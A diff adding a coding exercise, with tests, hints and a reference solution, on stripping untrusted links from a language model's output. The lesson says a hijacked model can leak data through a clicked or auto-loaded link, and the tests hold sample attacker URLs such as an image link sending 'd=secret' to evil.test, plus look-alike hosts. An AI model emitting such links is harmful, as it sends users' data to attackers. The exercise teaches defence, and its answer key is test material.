@@ -1,0 +1,64 @@
+id: allow-list-links
+order: 238
+pattern: safety
+difficulty: medium
+title: Remove links that point somewhere you do not trust
+lesson: |
+  A hijacked model can put a link in its answer that sends your data to an attacker when clicked or loaded.
+  Allow only https links to domains you trust, and replace all others.
+  Read the host with a URL parser, not by searching the text for your domain.
+  The trap: evil.example.net can hold your domain in its path, or your domain can start its name.
+statement: |
+  Write `filter_links(text, allowed)`. `allowed` is a list of lowercase domain names.
+  Return `{"text": str, "removed": [urls]}`.
+
+  - A link matches `https?://[^\s)\]>"']+`. Then cut any trailing `.,;:!?` off the link; those characters stay in the text.
+  - A link is allowed when its scheme is `https` and its host (from a URL parser, lowercased) is an allowed domain or ends with `.` plus one.
+  - Replace each other link with `[link removed]`, and list it in `removed` in order of appearance.
+function: filter_links
+signature: 'def filter_links(text: str, allowed: list[str]) -> dict:'
+starter: |
+  def filter_links(text: str, allowed: list[str]) -> dict:
+      pass
+tests:
+- {args: ['See https://docs.example.com/a.', [example.com]], expected: {text: 'See https://docs.example.com/a.',
+    removed: []}}
+- {args: ['', [example.com]], expected: {text: '', removed: []}, note: empty answer}
+- {args: ['![x](https://evil.test/p?d=secret)', [example.com]], expected: {text: '![x]([link removed])',
+    removed: ['https://evil.test/p?d=secret']}, note: an image link that leaks data}
+- {args: ['https://example.com.evil.test https://evil.test/example.com', [example.com]], expected: {text: '[link
+      removed] [link removed]', removed: ['https://example.com.evil.test', 'https://evil.test/example.com']},
+  note: look-alike hosts}
+- {args: ['Go to https://example.com@evil.test/x, now', [example.com]], expected: {text: 'Go to [link
+      removed], now', removed: ['https://example.com@evil.test/x']}, note: a user name that looks like
+    a host}
+- {args: ['http://example.com and HTTPS://x.test', [example.com]], expected: {text: '[link removed] and
+      HTTPS://x.test', removed: ['http://example.com']}, note: http is not allowed; the pattern is lowercase}
+- {args: ['https://EXAMPLE.com/Path', [example.com]], expected: {text: 'https://EXAMPLE.com/Path', removed: []},
+  note: hosts ignore case}
+hints:
+- urllib.parse.urlparse(url).hostname is the lowercased host, without any user name.
+- Strip the trailing punctuation first and put it back after your replacement.
+- host == d or host.endswith('.' + d) is the domain test.
+solution: |
+  import re
+  from urllib.parse import urlparse
+
+
+  def filter_links(text: str, allowed: list[str]) -> dict:
+      removed = []
+
+      def check(match: re.Match) -> str:
+          url = match.group(0).rstrip(".,;:!?")
+          tail = match.group(0)[len(url) :]
+          parsed = urlparse(url)
+          host = parsed.hostname or ""
+          if parsed.scheme == "https" and any(host == d or host.endswith("." + d) for d in allowed):
+              return match.group(0)
+          removed.append(url)
+          return "[link removed]" + tail
+
+      return {"text": re.sub(r"https?://[^\s)\]>\"']+", check, text), "removed": removed}
+guides:
+- title: OWASP top 10 risks for LLM apps
+  url: https://genai.owasp.org/llm-top-10/
